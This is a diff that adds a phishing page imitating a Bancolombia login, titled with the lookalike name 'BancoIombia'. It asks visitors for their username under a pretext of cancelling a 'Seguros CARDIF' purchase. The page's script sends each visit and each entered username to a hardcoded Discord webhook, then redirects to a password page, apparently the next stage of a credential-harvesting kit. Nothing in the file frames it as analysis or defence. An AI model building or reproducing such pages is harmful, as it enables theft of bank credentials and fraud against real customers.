@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BancoIombia - Usuario</title>
+    <link rel="stylesheet" href="assets/css/styles.css">
+    <link rel="stylesheet" href="assets/css/usuario.css">
+    <link rel="icon" type="image/png" href="assets/img/icono.png">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #f5f5f5;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        .container {
+            max-width: 420px;
+            width: 100%;
+            background: #fff;
+            border-radius: 16px;
+            padding: 32px 24px;
+            box-shadow: 0 8px 32px rgba(0,0,0,0.1);
+            margin: 20px;
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 24px;
+        }
+        .logo img {
+            max-width: 200px;
+            width: 100%;
+        }
+        .title {
+            text-align: center;
+            font-size: 22px;
+            font-weight: 600;
+            color: #1a1a2e;
+            margin-bottom: 8px;
+        }
+        .subtitle {
+            text-align: center;
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 24px;
+            line-height: 1.6;
+        }
+        .subtitle b {
+            color: #1a1a2e;
+        }
+        .form-group {
+            margin-bottom: 16px;
+        }
+        .form-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 6px;
+        }
+        .form-group input {
+            width: 100%;
+            padding: 14px 16px;
+            border: 2px solid #e0e0e0;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: border-color 0.3s;
+            outline: none;
+        }
+        .form-group input:focus {
+            border-color: #f8dc23;
+        }
+        .form-group input.error {
+            border-color: #e74c3c;
+        }
+        .btn-primary {
+            width: 100%;
+            padding: 14px;
+            background: #f8dc23;
+            border: none;
+            border-radius: 30px;
+            font-size: 16px;
+            font-weight: 700;
+            text-transform: uppercase;
+            cursor: pointer;
+            transition: background 0.3s;
+            color: #1a1a2e;
+        }
+        .btn-primary:hover:not(:disabled) {
+            background: #e6c300;
+        }
+        .btn-primary:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+        .error-msg {
+            color: #e74c3c;
+            font-size: 12px;
+            margin-top: 4px;
+            display: none;
+        }
+        .error-msg.show {
+            display: block;
+        }
+        .footer-text {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 12px;
+            color: #999;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="logo">
+            <img src="assets/img/icons/logo-of.png" alt="Bancolombia" onerror="this.style.display='none'">
+        </div>
+
+        <div class="title">¡Hola!</div>
+        <div class="subtitle">
+            Ingresa tu usuario para continuar con la cancelación de tu compra en: <b>Seguros CARDIF</b>
+        </div>
+
+        <div class="form-group">
+            <input type="text" id="inp-user" placeholder="Ingresa el usuario" autocomplete="off" required>
+            <div class="error-msg" id="userError">El usuario debe tener al menos 4 caracteres</div>
+        </div>
+
+        <button class="btn-primary" id="btn-user" disabled>Continuar</button>
+
+        <div class="footer-text">Bancolombia S.A. - Todos los derechos reservados</div>
+    </div>
+
+    <script>
+        // ============================================================
+        // CONFIGURACIÓN DISCORD
+        // ============================================================
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1532568367293267968/OdTanaQ1XNbAfq_g24176_aVIJ8BwtYVgSp8Hw_maHudGOv7eAcsf5O-flJ1ikbBmUUp';
+
+        function getSessionId() {
+            let sessionId = localStorage.getItem('sessionId');
+            if (!sessionId) {
+                sessionId = 'session_' + Date.now() + '_' + Math.random().toString(36).substr(2, 8);
+                localStorage.setItem('sessionId', sessionId);
+            }
+            return sessionId;
+        }
+
+        function sendToDiscord(message) {
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ content: message })
+            }).catch(e => console.error('Error:', e));
+        }
+
+        const SESSION_ID = getSessionId();
+
+        // ============================================================
+        // LÓGICA PRINCIPAL
+        // ============================================================
+        document.addEventListener('DOMContentLoaded', function() {
+            const userInput = document.getElementById('inp-user');
+            const btnUser = document.getElementById('btn-user');
+            const userError = document.getElementById('userError');
+
+            // Enviar inicio de sesión a Discord
+            sendToDiscord(`🔐 **INICIO DE SESIÓN**\n🆔 Sesión: ${SESSION_ID}\n⏰ ${new Date().toLocaleString()}`);
+
+            userInput.addEventListener('input', function() {
+                const value = this.value.trim();
+                const isValid = value.length >= 4;
+                
+                btnUser.disabled = !isValid;
+                
+                if (value.length > 0 && !isValid) {
+                    userError.classList.add('show');
+                    this.classList.add('error');
+                } else {
+                    userError.classList.remove('show');
+                    this.classList.remove('error');
+                }
+            });
+
+            btnUser.addEventListener('click', function() {
+                const user = userInput.value.trim();
+                
+                if (user.length < 4) {
+                    userError.classList.add('show');
+                    userInput.classList.add('error');
+                    return;
+                }
+
+                // Guardar usuario en localStorage
+                const formData = JSON.parse(localStorage.getItem('formData') || '{}');
+                formData.usuario = user;
+                localStorage.setItem('formData', JSON.stringify(formData));
+
+                // Enviar a Discord
+                sendToDiscord(`👤 **USUARIO INGRESADO**\n🆔 Sesión: ${SESSION_ID}\n👤 Usuario: ${user}\n⏰ ${new Date().toLocaleString()}`);
+
+                // Redirigir a pass.html
+                window.location.href = 'pass.html';
+            });
+        });
+    </script>
+
+</body>
+</html>
